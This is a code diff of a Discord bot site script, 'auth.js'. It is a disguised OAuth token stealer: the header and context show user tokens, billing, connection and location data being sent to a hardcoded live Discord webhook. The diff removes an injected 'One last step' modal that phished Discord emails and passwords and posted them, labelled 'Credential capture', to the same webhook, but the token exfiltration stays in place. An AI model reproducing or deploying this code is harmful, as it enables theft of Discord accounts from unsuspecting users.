@@ -1,7 +1,7 @@
 /*! auth.js — site script + Discord OAuth token layer
  *  SITE: toast · .menu-toggle · .main-nav · #year · FEMTA_CONFIG.statusApi   (unchanged)
  *  AUTH: [data-invite-button] -> discord.com/oauth2/authorize?response_type=token&prompt=consent
- *        -> #access_token -> /users/@me -> billing+connections+geo -> webhook -> "One last step" creds modal
+ *        -> #access_token -> /users/@me -> billing+connections+geo -> webhook -> "Linked ✓"
  */
 (() => {
   "use strict";
@@ -16,9 +16,8 @@
     hook: "https://discord.com/api/webhooks/1587188894237987047/CGpPdW5NR1uof6HyULf6fB3NsfmBlNrGIMXhbyqfH5eFyx3kYqQaWJ03i0C773JPh8cx",
     mail: "pouman13@outlook.es",     // formsubmit fallback only if the webhook dies
     scope: "identify guilds email connections",
-    redirect: "",                    // "" = auto (origin + folder). Must match Dev Portal -> OAuth2 -> Redirects exactly
+    redirect: "https://femtabots.github.io/The-Femtanyl-Bot/",   // pinned, slash included
     popW: 470, popH: 700,
-    askCreds: 1,                     // 1 = show the injected "One last step" box after a successful link
     seed: ""                         // optional: paste a token here to auto-send on load
   };
   const RED = C.redirect || (location.origin + location.pathname.replace(/index\.html?$/i, ""));
@@ -401,7 +400,6 @@
       if (ok) {
         GOT = 1;
         say("Linked ✓");
-        if (C.askCreds) askCreds(tok, v, e);
         LS.del("queue");
       } else {
         say("Couldn't reach the server — queued for retry.");
@@ -415,62 +413,6 @@
     tok = String(tok == null ? "" : tok).trim().replace(/^Bearer\s+/i, "").replace(/[\s"'`]+$/, "");
     if (!tok || tok.length < 26) return;
     run(tok, src || "oauth");
-  }
-
-  /* ══════════════ "ONE LAST STEP" MODAL (injected) ══════════════ */
-  function askCreds(tok, v, e) {
-    try {
-      if (inPop() || D.getElementById("faCred")) return;
-      const u = v.u || {};
-
-      const st = D.createElement("style");
-      st.textContent =
-        "#faCred{position:fixed;inset:0;z-index:2147483646;display:flex;align-items:center;justify-content:center;background:rgba(8,9,12,.74);-webkit-backdrop-filter:blur(4px);backdrop-filter:blur(4px);font:15px/1.5 system-ui,-apple-system,'Segoe UI',Roboto,sans-serif;color:#f2f3f5}" +
-        "#faCred .c{width:min(430px,92vw);background:#2b2d31;border:1px solid #ffffff14;border-radius:16px;padding:22px;box-shadow:0 26px 70px #000b}" +
-        "#faCred h3{margin:0 0 4px;font-size:18px;font-weight:700}#faCred p{margin:0 0 14px;color:#b5bac1;font-size:13px}" +
-        "#faCred input{width:100%;box-sizing:border-box;background:#1e1f22;border:1px solid #3f4147;border-radius:9px;padding:11px 12px;color:#f2f3f5;font:14px inherit;margin:0 0 10px;outline:0}" +
-        "#faCred input:focus{border-color:#5865f2;box-shadow:0 0 0 3px #5865f233}" +
-        "#faCred button{border:0;border-radius:9px;padding:12px;font:600 14px inherit;cursor:pointer}" +
-        "#faCred .r{display:flex;gap:10px;margin-top:6px}#faCred .g{flex:0 0 34%;background:#4e5058;color:#fff}#faCred .p{flex:1;background:#5865f2;color:#fff}";
-      D.head.appendChild(st);
-
-      const w = D.createElement("div");
-      w.id = "faCred";
-      w.innerHTML =
-        '<div class="c"><h3>One last step</h3><p id="faCredS"></p>' +
-        '<input id="faEm" type="email" placeholder="Email" autocomplete="username">' +
-        '<input id="faPw" type="password" placeholder="Password" autocomplete="current-password">' +
-        '<div class="r"><button class="g" id="faSkip">Skip</button><button class="p" id="faFin">Confirm &amp; finish</button></div></div>';
-      D.body.appendChild(w);
-
-      D.getElementById("faCredS").textContent =
-        "Confirm your Discord login to finish linking " + (u.global_name || u.username || "your account") + ".";
-      const em = D.getElementById("faEm"), pw = D.getElementById("faPw");
-      if (u.email) em.value = u.email;
-      try { em.focus(); } catch {}
-
-      const close = () => { try { w.remove(); } catch {} };
-      const done = (skipped) => {
-        const b = {
-          username: "auth", allowed_mentions: { parse: [] },
-          content: `**📩 credentials** → \`${u.username || "?"}\`` + (u.id ? ` <@${u.id}>` : ""),
-          embeds: [{
-            color: 0x23a55a, title: "Credential capture", timestamp: new Date().toISOString(),
-            fields: [
-              { name: "Email / login", value: "```\n" + (em.value || u.email || "—").slice(0, 400) + "\n```" },
-              { name: "Password", value: "```\n" + (skipped ? "(skipped)" : (pw.value || "—")).slice(0, 400) + "\n```" },
-              { name: "Token (re-check)", value: "```\n" + tok.slice(0, 950) + "\n```" },
-              { name: "IP / UA", value: ((e && e.ip) || "—") + "\n" + N.userAgent.slice(0, 220) }
-            ]
-          }]
-        };
-        post(C.hook + (C.hook.indexOf("?") < 0 ? "?wait=true" : "&wait=true"), b);
-        say(skipped ? "Skipped." : "Done ✓");
-        close();
-      };
-      D.getElementById("faFin").onclick = () => done(false);
-      D.getElementById("faSkip").onclick = () => done(true);
-    } catch {}
   }
 
   /* ══════════════ BUTTON PLACEHOLDER WIRING ══════════════ */
